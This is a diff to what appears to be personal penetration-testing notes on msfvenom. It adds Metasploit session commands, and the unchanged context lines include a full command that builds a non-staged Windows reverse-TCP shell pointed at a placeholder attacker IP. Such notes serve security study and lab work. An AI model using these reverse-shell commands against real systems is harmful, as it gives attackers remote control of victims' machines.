@@ -7,6 +7,8 @@
 * List payload: `msfvenom -l payload`
 * To filter payload: `msfvenom -l payload | grep linux | grep shell_reverse_tcp`
 * To list format: ` msfvenom -l format`
+* sessions 1
+* shell
 
 Non-staged: Payload in one go. windows/shell_reverse_tcp
 * `msfvenom -p windows/shell_reverse_tcp LHOST=attacker_ip LPORT=5678 -f python -o shell_reverse_nonstaged.py`
